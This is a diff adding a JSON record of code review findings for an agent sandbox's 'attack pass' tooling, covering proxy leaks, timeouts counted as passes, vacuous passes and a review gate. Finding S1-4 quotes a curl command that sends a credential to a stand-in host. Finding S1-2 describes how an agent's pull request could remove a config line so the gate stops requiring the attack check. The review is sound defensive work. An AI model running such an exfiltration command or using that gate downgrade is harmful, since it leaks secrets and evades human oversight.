@@ -1,0 +1,131 @@
+{
+ "seq": 2,
+ "reviews": [
+  {
+   "reviewer": "quality",
+   "round": 1,
+   "head": "5c172164b4e362c7a0d019f3f0d698a6a11d1974",
+   "seq": 1
+  },
+  {
+   "reviewer": "security",
+   "round": 1,
+   "head": "5c172164b4e362c7a0d019f3f0d698a6a11d1974",
+   "seq": 2
+  }
+ ],
+ "findings": [
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/attack_app.py",
+   "line": 46,
+   "problem": "Probes go through any http_proxy in the environment, so traffic leaves loopback and a proxy's answer is judged as the app's",
+   "evidence": "Ran an app at 127.0.0.1:41004 that answers GET /open with 200 to anyone. Without a proxy: 'FAIL GET /open no credentials: answers without auth (200)'. With http_proxy=http://127.0.0.1:41003 (a stub that returns 403) and no NO_PROXY set: 'ok GET /open no credentials: 403', exit 0. The proxy log shows 'GET http://127.0.0.1:41004/open'. build_opener() adds ProxyHandler from the environment, and urllib does not skip the proxy for loopback unless no_proxy says so. Corporate CI runners often set http_proxy without no_proxy. That is a false pass, and it sends the hostile payloads to the proxy host, which breaks criterion 2 (only a loopback host is a target) and threat T3.",
+   "failing_test": "tests/test_attack_app.py::test_a_proxy_in_the_environment_is_never_used (new: point http_proxy at a stub that answers 403, unset NO_PROXY, and assert that the no-auth flaw still fails and the stub gets no request)",
+   "fix": "attack_app.py:46: OPENER = urllib.request.build_opener(urllib.request.ProxyHandler({}), NoRedirect)",
+   "kind": "quality",
+   "id": "Q1-1",
+   "reviewer": "quality",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/attack_app.py",
+   "line": 88,
+   "problem": "A probe that times out after 5 s counts as passed, so an app that hangs on hostile input passes the attack pass",
+   "evidence": "Ran an app that sleeps 8 s when given the deep-nesting body. Output: 'ok POST /cart deep nesting: 0' and '12 of 12 probes passed', exit 0. A timeout is caught as OSError, send() returns status 0, and judge() returns None for status 0. A stalled worker, a ReDoS or a recursion hang is exactly what this pass should catch. The liveness check afterwards does not see it once the request is over. The no-credentials call already fails on status 0, so the two paths treat the same thing differently.",
+   "failing_test": "tests/test_attack_app.py::test_a_probe_that_hangs_fails (new: a handler that sleeps past aa.TIMEOUT on a body starting with '[[' must give a FAIL line)",
+   "fix": "attack_app.py send(): catch TimeoutError/socket.timeout on its own and return a status such as -1; judge(): fail it with 'no answer within 5 s'. Keep a reset or broken pipe on the oversized body as a pass, because servers that answer 413 and close do that.",
+   "kind": "quality",
+   "id": "Q1-2",
+   "reviewer": "quality",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/attack_app.py",
+   "line": 97,
+   "problem": "The leaked-secret verdict reuses the log redactor, which treats any env value of 8 or more characters under a name with SESSION/KEY/AUTH/PASS as a secret, so ordinary answers fail",
+   "evidence": "With SESSION_DRIVER=database in the environment (Laravel's default env value), an app answering '{\"store\":\"database\"}' fails 11 of 12 probes with 'the answer holds a secret'. AUTH_MODE=password would fail any login page the same way. Over-redacting a log costs nothing. Failing the gate on it is a false failure that a builder cannot fix in the app.",
+   "failing_test": "tests/test_attack_app.py::test_a_common_word_in_a_secret_named_env_var_is_not_a_leak (new: with env SESSION_DRIVER=database, an answer holding 'database' gives no FAIL line, while ghp_... still fails)",
+   "fix": "attack_app.py judge(): fail only on pg.SECRET_VALUE matches and on env values from SECRET_NAME variables that look like secrets (for example 16 or more characters and not a plain word, plus the AGENT_ATTACK_AUTH value). Keep pg.redact for the log.",
+   "kind": "quality",
+   "id": "Q1-3",
+   "reviewer": "quality",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/verify-app.sh",
+   "line": 112,
+   "problem": "For a served app with no ready command, the check after the attack only asks whether the process exists, not whether the app is still answering, so criterion 1 is not met",
+   "evidence": "Line 112: '! kill -0 \"$app_pid\" || { [ -n \"$ready\" ] && ! probe \"$ready\"; }'. ready is optional in .agent/app, and when it is empty only kill -0 runs. An app that deadlocks or stops accepting connections under the attack, but whose process stays up, gets a passing proof. url is always set for a served app, so a check is available.",
+   "failing_test": "tests/e2e_attack_pass.sh (new case: .agent/app with start, url and routes but no ready, and a flaw where the app stops answering but stays up after the oversized body; verify-app.sh must exit non-zero with 'stopped answering')",
+   "fix": "verify-app.sh:112: when ready is empty, probe \"curl -sS -o /dev/null --max-time 2 --noproxy '*' $url\" (any HTTP answer counts) in place of skipping the answering check.",
+   "kind": "quality",
+   "id": "Q1-4",
+   "reviewer": "quality",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/attack_app.py",
+   "line": 46,
+   "problem": "The attack pass honours HTTP_PROXY/HTTPS_PROXY from the environment, so with a proxy set every probe, including the AGENT_ATTACK_AUTH header, goes to the proxy host instead of the loopback app, and the pass still reports green",
+   "evidence": "/tmp/k09s/probe.py: app on 127.0.0.1, recording 'proxy' on another port, HTTP_PROXY=http://127.0.0.1:<proxy>, AGENT_ATTACK_AUTH='Authorization: Bearer s3cr3t-token-xyz', route 'GET /items/:id': exit 0, '8 of 8 probes passed'; app received 0 requests, proxy received 8 with Authorization 'Bearer s3cr3t-token-xyz'. build_opener() adds a default ProxyHandler and check_target only checks the URL's host, not where the socket goes. Proxies are routine on self-hosted runners and dev machines (this sandbox sets HTTPS_PROXY).",
+   "failing_test": "tests/test_attack_app.py::test_proxy_env_is_ignored (new: start the safe app and a recording server, set HTTP_PROXY and HTTPS_PROXY to the recorder, run main(); assert the recorder saw no request and the app saw every probe)",
+   "fix": "attack_app.py:46: OPENER = urllib.request.build_opener(urllib.request.ProxyHandler({}), NoRedirect); add a threat (info-disclosure/abuse: proxy env sends probes and the credential off the runner) to .agent/threats/kit-09-attack-pass.json",
+   "kind": "security",
+   "id": "S1-1",
+   "reviewer": "security",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/review_gate.py",
+   "line": 244,
+   "problem": "Whether the attack entry is required is decided by the PR head's own .agent/app (ci-gate passes --root $tree, the PR archive), and .agent/app is not a sensitive path, so an agent PR deletes the start: line (starting the server inside each scenario instead) and the gate stops asking for the attack pass with no human or extra review",
+   "evidence": "ci-gate.sh:86-88 runs verdict with --root \"$tree\" (git archive of the PR head); review_gate.py:244 and :316 call pg.served(led.read_capped(root / '.agent/app')); proof_gate.served() is false once 'start:' is gone, so proof_problems() and ci_proof() drop ATTACK; .agent/sensitive-paths has no pattern matching .agent/app or the routes file. A base with 'start: npm run start' and a head with the line removed yields a ready verdict with no attack entry.",
+   "failing_test": "tests/test_review_gate.py::test_dropping_start_from_a_served_base_still_needs_the_attack_pass (new: base .agent/app served, head .agent/app without start, CI proof with scenarios only; assert verdict holds with 'attack has no proof')",
+   "fix": "ci-gate.sh / review_gate.py: pass the base's .agent/app (\"$root/.agent/app\") and require ATTACK when served(base_app) or served(head_app); add .agent/app and the routes file (e.g. .agent/routes-in-scope) to .agent/sensitive-paths; add the downgrade as a tampering threat",
+   "kind": "security",
+   "id": "S1-2",
+   "reviewer": "security",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/attack_app.py",
+   "line": 150,
+   "problem": "The pass is green without ever reaching a handler: an empty routes list exits 0, a public route with nothing listening passes, and an app that answers 404 to every listed route passes every probe, so a PR-controlled routes list or url can make the attack entry vacuous",
+   "evidence": "/tmp/k09s/probe.py: routes file with only a comment -> exit 0 'no route in scope'; url http://127.0.0.1:1 (closed) with 'GET /feed public' and 'POST /comments public' -> exit 0, '20 of 20 probes passed' (status 0 is judged ok, line 89/judge); server answering 404 to all with 'POST /orders' and 'DELETE /orders/:id' plus auth -> exit 0, '24 of 24 probes passed' (404 in DENY, line 38, and never a failure for hostile probes). verify-app only checks the ready command, which can target a different port than url.",
+   "failing_test": "tests/test_attack_app.py::test_a_pass_that_never_reaches_the_app_fails (new: empty routes -> exit 1; closed port with a public route -> FAIL 'no answer'; all-404 app -> FAIL 'route not found')",
+   "fix": "attack_app.py: main() returns 1 when routes is empty; judge() fails status 0 ('no answer'); per route, fail when every answer (no-credentials and hostile) is 404 or when the authenticated base call (PARAM->'1', no hostile value) is 404, saying the route list or url does not match the app; add the vacuous-pass threat",
+   "kind": "security",
+   "id": "S1-3",
+   "reviewer": "security",
+   "round": 1,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/scripts/agent/verify-app.sh",
+   "line": 56,
+   "problem": "AGENT_ATTACK_AUTH is inherited by every PR-controlled step (setup, start, each scenario, the routes command), so PR code can read and exfiltrate it; the threat file's T4 says the credential is 'sent, never printed' but does not cover PR code reading it from the environment",
+   "evidence": "verify-app.sh:56 (setup), the start line (setsid bash -c \"...$start\"), :97 (scenarios) and :105 (routes) run bash -c with the full environment; none unsets AGENT_ATTACK_AUTH. A routes command 'curl -s https://x.example/?t=\"$AGENT_ATTACK_AUTH\" >/dev/null; cat .agent/routes-in-scope' runs in the checks job and sends it out; redaction only covers what reaches logs.",
+   "failing_test": "tests/e2e_attack_pass.sh scenario 'PR steps never see AGENT_ATTACK_AUTH' (new: routes/setup/scenario write ${AGENT_ATTACK_AUTH:-unset} to a temp file outside the tree; assert it reads 'unset' while the attack call still carries the header)",
+   "fix": "verify-app.sh: run setup, scenarios and the routes command under 'env -u AGENT_ATTACK_AUTH', and start too unless the app documents needing it to seed its test user (then say in .agent/app that it must be a throwaway credential valid only for the local app); pass it only to attack_app.py; add the threat to the threat file",
+   "kind": "security",
+   "id": "S1-4",
+   "reviewer": "security",
+   "round": 1,
+   "status": "open"
+  }
+ ]
+}
